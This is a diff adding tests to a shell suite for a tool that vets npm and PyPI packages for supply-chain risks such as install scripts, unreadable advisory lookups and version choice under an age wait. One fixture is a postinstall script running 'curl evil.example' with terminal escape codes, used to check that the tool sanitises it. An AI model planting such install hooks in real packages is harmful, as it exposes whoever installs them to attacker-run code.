@@ -83,11 +83,13 @@ npm_package() {
 
 # Everything else an npm check reads, for one name and version.
 npm_rest() {  # <name> <version> <downloads> [osv-version-json] [osv-package-json]
-  local name=$1 v=$2
+  local name=$1 v=$2 osv_v=${4:-} osv_p=${5:-}
+  [ -n "$osv_v" ] || osv_v='{}'
+  [ -n "$osv_p" ] || osv_p='{}'
   serve "https://api.deps.dev/v3/systems/npm/packages/$(uri "$name")/versions/$(uri "$v")" - 200 \
     '{"relatedProjects":[{"projectKey":{"id":"github.com/example/widget"},"relationProvenance":"UNVERIFIED_METADATA","relationType":"SOURCE_REPO"},{"projectKey":{"id":"github.com/example/widget"},"relationProvenance":"SLSA_ATTESTATION","relationType":"SOURCE_REPO"}]}'
   serve "https://api.npmjs.org/downloads/point/last-week/$name" - 200 "{\"downloads\":$3}"
-  osv "$name" npm "$v" "${4:-{\}}" "${5:-{\}}"
+  osv "$name" npm "$v" "$osv_v" "$osv_p"
 }
 
 osv() {  # <name> <ecosystem> <version> <answer-for-version> <answer-for-package>
@@ -156,6 +158,27 @@ test_install_scripts_and_deprecation_are_flagged() {
   pass "fm-pkg-check: install scripts and deprecation are red flags"
 }
 
+# Package-supplied script text reaches the terminal and the security log only
+# without control characters, and cut to 200 characters.
+test_install_script_text_is_cleaned_and_capped() {
+  fresh
+  local long script out row
+  long=$(printf 'x%.0s' $(seq 1 300))
+  script=$(jq -cn --arg s "curl evil.example"$'\033[2K\r'"npm test $long" '{scripts: {postinstall: $s}}')
+  npm_package fixture-native 900 1.2.0 "1.2.0:200:$script"
+  npm_rest fixture-native 1.2.0 52000
+  out=$("$CHECK" npm fixture-native)
+  expect_code 1 "$?" "an install script is a red flag"
+  case "$out" in *$'\033'*|*$'\r'*) fail "the terminal output must not carry the script's control characters" ;; esac
+  assert_contains "$out" "postinstall: curl evil.example [2K npm test x" "the script is shown with its control characters as spaces"
+  row=$(grep '| first-look |' "$LOG")
+  case "$row" in *$'\033'*|*$'\r'*) fail "the log row must not carry the script's control characters" ;; esac
+  assert_contains "$row" "postinstall: curl evil.example [2K npm test x" "the script is logged"
+  assert_contains "$row" "xxx...)" "the logged script is cut short"
+  assert_not_contains "$row" "$long" "the whole 300-character tail is not logged"
+  pass "fm-pkg-check: install script text is cleaned and capped before it is shown or logged"
+}
+
 test_a_name_not_on_the_registry_is_flagged() {
   fresh
   serve "https://registry.npmjs.org/fixture-invented" - 404 '{"error":"Not found"}'
@@ -178,6 +201,23 @@ test_a_lookup_that_fails_is_never_ok() {
   assert_contains "$out" "could not read OSV" "the failed lookup is the reason"
   assert_grep "open: lookup failed; run the check again" "$LOG" "the row says to run it again"
   pass "fm-pkg-check: a check that could not run is a red flag, never an ok"
+}
+
+# An OSV reply that is not one JSON object, or whose findings cannot be read,
+# is a failed lookup, never "none".
+test_an_unreadable_osv_reply_is_never_ok() {
+  local reply_v reply_p out
+  for pair in '[]|{}' '{}|[]' '{"vulns":["GHSA-x"]}|{}'; do
+    reply_v=${pair%%|*} reply_p=${pair#*|}
+    fresh
+    npm_package fixture-widget 900 2.1.0 2.1.0:200
+    npm_rest fixture-widget 2.1.0 52000 "$reply_v" "$reply_p"
+    out=$("$CHECK" npm fixture-widget)
+    expect_code 1 "$?" "OSV replies '$reply_v' and '$reply_p' fail the check"
+    assert_contains "$out" "advisories:     unknown" "advisories are unknown for '$reply_v' and '$reply_p'"
+    assert_contains "$out" "could not read OSV (HTTP 200/200)" "the failed lookup is the reason for '$reply_v' and '$reply_p'"
+  done
+  pass "fm-pkg-check: an OSV reply that cannot be read is a red flag, never an ok"
 }
 
 test_a_widely_used_lookalike_is_noted_not_flagged() {
@@ -215,6 +255,26 @@ test_pypi_sdist_only_and_yanked_releases() {
   pass "fm-pkg-check: PyPI picks around yanked releases and flags source builds"
 }
 
+# Under the age wait an install takes the highest release old enough, as pip
+# and uv order versions (PEP 440), not the most recent upload: here 2.0.0,
+# though the 1.9.5 backport was uploaded later and 1.10.0 sorts after it as text.
+test_pypi_age_wait_picks_the_highest_version_old_enough() {
+  fresh
+  local doc out
+  doc=$(jq -cn --arg d2 "$(ago 2)" --arg d10 "$(ago 10)" --arg d20 "$(ago 20)" --arg d25 "$(ago 25)" --arg d400 "$(ago 400)" '
+    def rel($t): [{packagetype: "bdist_wheel", upload_time_iso_8601: $t, yanked: false}];
+    {info: {version: "2.1.0", project_urls: {Source: "https://github.com/example/fixture-lib"}},
+     releases: {"0.1.0": rel($d400), "2.1.0": rel($d2), "2.0.0": rel($d20), "1.10.0": rel($d25), "1.9.5": rel($d10), "2.0.1rc1": rel($d10)}}')
+  serve "https://pypi.org/pypi/fixture-lib/json" - 200 "$doc"
+  serve "https://api.deps.dev/v3/systems/pypi/packages/fixture-lib/versions/2.0.0" - 404 '{}'
+  serve "https://pypistats.org/api/packages/fixture-lib/recent" - 200 '{"data":{"last_week":9000}}'
+  osv fixture-lib PyPI 2.0.0 '{}' '{}'
+  out=$("$CHECK" pypi fixture-lib)
+  expect_code 0 "$?" "the release an install takes passes"
+  assert_contains "$out" "package:        pypi fixture-lib@2.0.0 (latest 2.1.0)" "the highest version past the age wait is judged"
+  pass "fm-pkg-check: PyPI judges the highest version the age wait allows"
+}
+
 test_usage_errors() {
   fresh
   "$CHECK" >/dev/null 2>&1
@@ -234,8 +294,11 @@ fm_test_run \
   test_a_lookalike_with_a_malware_entry_is_flagged_and_logged \
   test_the_age_wait_picks_the_newest_release_old_enough \
   test_install_scripts_and_deprecation_are_flagged \
+  test_install_script_text_is_cleaned_and_capped \
   test_a_name_not_on_the_registry_is_flagged \
   test_a_lookup_that_fails_is_never_ok \
+  test_an_unreadable_osv_reply_is_never_ok \
   test_a_widely_used_lookalike_is_noted_not_flagged \
   test_pypi_sdist_only_and_yanked_releases \
+  test_pypi_age_wait_picks_the_highest_version_old_enough \
   test_usage_errors
